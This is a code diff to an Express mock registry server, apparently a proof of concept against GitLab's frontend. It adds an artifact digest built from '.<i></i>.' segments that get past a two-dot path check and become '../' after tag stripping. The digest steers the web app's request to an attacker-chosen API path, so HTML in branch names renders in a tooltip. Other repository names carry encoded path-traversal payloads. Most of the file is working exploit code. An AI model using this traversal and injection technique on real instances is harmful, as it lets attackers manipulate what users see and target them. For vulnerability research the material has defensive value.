@@ -2,10 +2,23 @@
 // Data set v2 is kept unchanged. v3 only adds repository "fonataka/a" (one artifact),
 // as a control for the "fonataka/a?x" case: a normal "a" page should show that artifact.
 // ARTIFACTS keys are the repository name after "fonataka/", as Express decodes it.
+//
+// Data set v4 adds repository "fonataka/img" for the digest steering test (pushState + tooltip class).
+// Its only artifact has a digest that passes GitLab's check_path_traversal! (no two dots in a row)
+// and becomes real "../" segments after strip_tags (ArtifactEntity#digest).
+// In the SPA the digest link pushes it as a route param, the tags request is steered to
+// STEER_TARGET (default: branches API of project STEER_PID) and every branch name is shown as a tag name,
+// so the pull-command tooltip renders the HTML in the branch name (class, id, data-*).
+// Set STEER_PID (project id that holds the payload branch) or STEER_TARGET (any path, keep the trailing "?").
 const express = require('express');
- 
+
 const app = express();
- 
+
+const STEER_PID = process.env.STEER_PID || '36';
+const STEER_TARGET = process.env.STEER_TARGET || `api/v4/projects/${STEER_PID}/repository/branches?`;
+const STEER_HIDDEN_DOTS = '.<i></i>.'; // check sees ".<i></i>.", strip_tags leaves ".."
+const STEER_DIGEST = `sha256:0000/${Array(10).fill(STEER_HIDDEN_DOTS).join('/')}/${STEER_TARGET}`;
+
 const REPOSITORIES = [
   { id: 225, name: 'fonataka/web-frontendpoda', artifact_count: 3, pull_count: 11, creation_time: '2026-10-02T06:11:00.000Z', update_time: '2026-12-01T08:15:30.111Z' },
   { id: 226, name: 'fonataka/..', artifact_count: 2, pull_count: 5, creation_time: '2026-10-09T12:40:00.000Z', update_time: '2026-11-15T16:20:00.000Z' },
@@ -17,6 +30,7 @@ const REPOSITORIES = [
  { id: 231, name: 'fonataka/x\\..\\..\\..\\someTest\\poda', artifact_count: 1, pull_count: 2, creation_time: '2026-12-01T09:00:00.000Z', update_time: '2026-12-05T10:20:00.000Z' },
  { id: 231, name: 'fonataka/x\\%2e%2e\\%2e%2e\\%2e%2e\\someTest\\poda', artifact_count: 1, pull_count: 2, creation_time: '2026-12-01T09:00:00.000Z', update_time: '2026-12-05T10:20:00.000Z' },
  // { id: 231, name: 'fonataka/x\\%252e%252e\\%252e%252e\\%252e%252e\\someTest\\poda', artifact_count: 1, pull_count: 2, creation_time: '2026-12-01T09:00:00.000Z', update_time: '2026-12-05T10:20:00.000Z' },
+  { id: 232, name: 'fonataka/img', artifact_count: 1, pull_count: 1, creation_time: '2026-12-06T09:00:00.000Z', update_time: '2026-12-06T10:00:00.000Z' },
 ];
  
 const ARTIFACTS = {
@@ -47,6 +61,9 @@ const ARTIFACTS = {
   ],
   a: [
     { id: 7014, digest: 'sha256:4e1f0c7a9b2d6e8f35a1c0d4b7e9f2a6c8d1b3e5f7a9c2d4e6b8f0a1c3d5e7f9', tags: ['v3-a-latest'], size: 47185920, push_time: '2026-12-05T10:20:00.000Z' },
+  ],
+  img: [
+    { id: 7015, digest: STEER_DIGEST, tags: ['v4-steer'], size: 1234, push_time: '2026-12-06T10:00:00.000Z' },
   ],
 };
  
